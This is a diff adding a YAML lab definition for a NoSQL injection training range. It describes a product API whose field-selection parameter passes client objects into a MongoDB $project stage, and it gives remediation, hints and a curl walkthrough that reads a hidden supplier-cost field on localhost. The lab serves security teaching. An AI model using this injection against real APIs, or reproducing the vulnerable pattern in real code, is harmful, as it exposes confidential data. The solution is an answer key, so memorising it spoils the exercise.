@@ -1,0 +1,82 @@
+# REST-04: Choose your fields. Lab data for the NoSQLi Range academy.
+id: REST-04
+order: 26
+title: Choose your fields
+category: rest-api
+technique: aggregation
+api: rest
+api_entry: http://127.0.0.1:8680/api/v2 (OpenAPI document /api/v2/openapi.json)
+difficulty: Intermediate
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related: [CWE-200]
+summary: The product endpoint's field selection becomes a $project stage, and the old object form passes expressions into it.
+scenario: >-
+  GET /api/v2/products/{sku} returns the fields you list in fields (name,price,rating). Every product document also
+  holds the supplier's terms and unit cost (supplier.unitCostCents), which customers must never see; asking for
+  supplier fields gets "Supplier fields are not available".
+objective: Make the product API send you a product's supplier unit cost.
+application:
+  feature: Product details with field selection (app API v2)
+  route: GET /api/v2/products/{sku}
+  vulnerable_parameter: fields (query string; fields[name]=value is an object)
+  other_parameters: [sku]
+  query_context: Values of the fields object used as $project expressions in an aggregation
+  start: /developers
+query:
+  vulnerable: |-
+    db.products.aggregate([{ $match: { sku: "HOM-001", status: "published", audience: "consumer" } },
+                           { $project: { name: "$name", cost: "$supplier.unitCostCents" } }, { $limit: 1 }])
+  secure: |-
+    db.products.aggregate([{ $match: { sku: { $eq: "HOM-001" }, status: "published", audience: "consumer" } },
+                           { $project: { _id: 0, name: "$name", price: { $divide: ["$priceCents", 100] } } }, { $limit: 1 }])
+learning_objectives:
+  - Use a field-selection parameter to reach the aggregation pipeline.
+  - See why a denylist on output names does not stop an expression that reads a hidden field.
+prerequisites:
+  - AGG-02 helps.
+accounts:
+  - {username: (none), password: (none), role: Guest visitor}
+completion:
+  rule: cost_exposed
+  condition: The product API sent a product's supplier unit cost (under any field name).
+  evidence: The shop compares the values it sent with the product's unit cost and reports the field supplier.unitCostCents when it finds it; the validator checks the product.
+reset:
+  procedure: Rebuilds nm2_lab_rest04. Your progress is kept.
+  scope: [mongodb]
+secure_implementation:
+  reference: services/shop/src/features/api.js (region NM2:REST-04 secure, productFields)
+  summary: fields must be a string; each name must be a documented field, which maps to a fixed expression chosen by the server.
+code:
+  region: NM2:REST-04
+  vulnerable: services/shop/src/vulnerable/rest04-field-selection.js
+  secure: services/shop/src/features/api.js
+source_to_sink:
+  - "Source: fields in the query string of GET /api/v2/products/{sku} (fields[cost]=… is parsed into an object)."
+  - "Sink: the $project stage of db.products.aggregate([...]); the denylist checks the names only."
+  - "Observed: the product object in the JSON response."
+root_cause: Client values become aggregation expressions. The check looks at the output field names, not at what the expressions read.
+remediation:
+  - Map each documented field name to a fixed server-side expression; reject anything else.
+  - Never pass client objects into pipeline stages; accept a string and split it.
+hints:
+  - Try fields=name,supplier. What does the error tell you about the check?
+  - This API parses query strings with brackets support. What does fields[x]=1 become?
+  - In $project, a string value that starts with $ is a field path.
+solution:
+  walkthrough:
+    - text: 'In the browser where you launched the lab, open the developer tools and copy the Cookie header of any NexaMart2 request into a shell variable. The nexamart2_lab cookie sends your requests to this lab:'
+      code: |-
+        C='nexamart2_lab=…; nexamart2_build=vulnerable'
+    - text: 'The documented form, and the denylist:'
+      code: |-
+        curl -s 'http://127.0.0.1:8680/api/v2/products/HOM-001?fields=name,price' -H "Cookie: $C"
+        curl -s 'http://127.0.0.1:8680/api/v2/products/HOM-001?fields=name,supplier' -H "Cookie: $C"
+    - text: 'The object form puts your values into $project. Name the output anything and read the hidden field with a $ path (-g keeps curl from reading the brackets):'
+      code: |-
+        curl -s -g -H "Cookie: $C" 'http://127.0.0.1:8680/api/v2/products/HOM-001?fields[name]=1&fields[cost]=$supplier.unitCostCents'
+    - text: The response holds "cost" with the supplier's unit cost in cents and the lab is solved. In the secure build fields must be a list of documented names (400).
+database_notes: '$project accepts field paths ("$a.b") and any expression ({ $toString: "$a.b" }), so the output name says nothing about the data.'
+regression_test: tests/e2e/test_labs.py::test_exploit[REST-04-vulnerable]
